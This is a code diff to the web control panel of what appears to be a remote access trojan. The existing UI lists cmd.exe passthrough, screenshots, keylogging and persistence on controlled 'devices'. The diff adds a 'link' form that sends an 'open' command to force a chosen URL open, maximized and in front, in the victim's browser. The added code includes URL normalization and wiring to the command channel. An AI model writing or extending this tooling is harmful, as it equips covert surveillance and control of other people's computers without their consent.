@@ -181,6 +181,12 @@
     padding: 8px 16px; border: 0; border-radius: 8px;
     background: var(--accent); color: #04101d; font-weight: 700; font-size: 12.5px;
   }
+  .cmdbar.linkbar { border-top: 0; padding-top: 0; }
+  .cmdbar .tag {
+    font-family: var(--mono); font-size: 11px; font-weight: 700; letter-spacing: .6px;
+    text-transform: uppercase; color: var(--accent); white-space: nowrap;
+    border: 1px solid var(--line-2); border-radius: 6px; padding: 4px 8px; background: var(--panel-2);
+  }
 
   .tools { padding: 10px 14px 12px; background: var(--panel); border-top: 1px solid var(--line); display: flex; flex-direction: column; gap: 8px; }
   .chips { display: flex; flex-wrap: wrap; gap: 6px; align-items: center; }
@@ -286,6 +292,11 @@
           <span id="cmd-prompt" class="prompt">$</span>
           <input id="cmd-input" type="text" placeholder="select a device…" spellcheck="false" autocomplete="off" disabled>
           <button id="cmd-send" type="submit" disabled>send</button>
+        </form>
+        <form id="link-form" class="cmdbar linkbar" autocomplete="off">
+          <span class="tag">link</span>
+          <input id="link-input" type="text" placeholder="select a device…" spellcheck="false" autocomplete="off" disabled>
+          <button id="link-send" type="submit" disabled>open on device</button>
         </form>
       </section>
 
@@ -737,12 +748,20 @@
       : !online ? 'device offline'
       : busy ? 'waiting for previous command to finish…'
       : 'cmd.exe passthrough — or sysinfo, ls, cd, download, screenshot, keylog start, persist…';
+    const linkInput = $('#link-input');
+    linkInput.disabled = locked;
+    $('#link-send').disabled = locked;
+    linkInput.placeholder = !selected ? 'select a device…'
+      : !online ? 'device offline'
+      : busy ? 'waiting for previous command to finish…'
+      : 'paste a link (e.g. google.com) — opens in their default browser, maximized + in front';
     document.querySelectorAll('[data-cmd]').forEach((b) => {
       const isDanger = b.dataset.cmd === 'uninstall';
       b.disabled = !online || (busy && !isDanger);
     });
     $('#btn-upload').disabled = locked;
     $('#cmd-form').title = busy ? 'one command per device at a time' : '';
+    $('#link-form').title = busy ? 'one command per device at a time' : '';
   }
 
   async function sendCommand(text) {
@@ -837,6 +856,38 @@
     renderedDev = null;
     eventsRev++;
     renderTerminal();
+  });
+
+  function normalizeLink(raw) {
+    let s = String(raw || '').trim();
+    if (!s) return '';
+    if (/^[a-z][a-z0-9+.-]*:\/\//i.test(s)) {
+      try {
+        const u = new URL(s);
+        return (u.protocol === 'http:' || u.protocol === 'https:') && u.hostname ? s : '';
+      } catch (_) { return ''; }
+    }
+    const m = s.match(/^([a-z][a-z0-9+.-]*):(.*)$/i);
+    if (m && !/^\d+([\/?#]|$)/.test(m[2])) return ''; // reject javascript:, file:, mailto: ...
+    s = 'https://' + s;
+    try {
+      const u = new URL(s);
+      return u.hostname ? s : '';
+    } catch (_) { return ''; }
+  }
+
+  $('#link-form').addEventListener('submit', (e) => {
+    e.preventDefault();
+    if (!selected) return;
+    const input = $('#link-input');
+    const url = normalizeLink(input.value);
+    if (!url) {
+      toast('enter a valid link — e.g. google.com or https://example.com', true);
+      input.focus();
+      return;
+    }
+    input.value = '';
+    sendCommand('open ' + url);
   });
 
   $('#cmd-form').addEventListener('submit', (e) => {
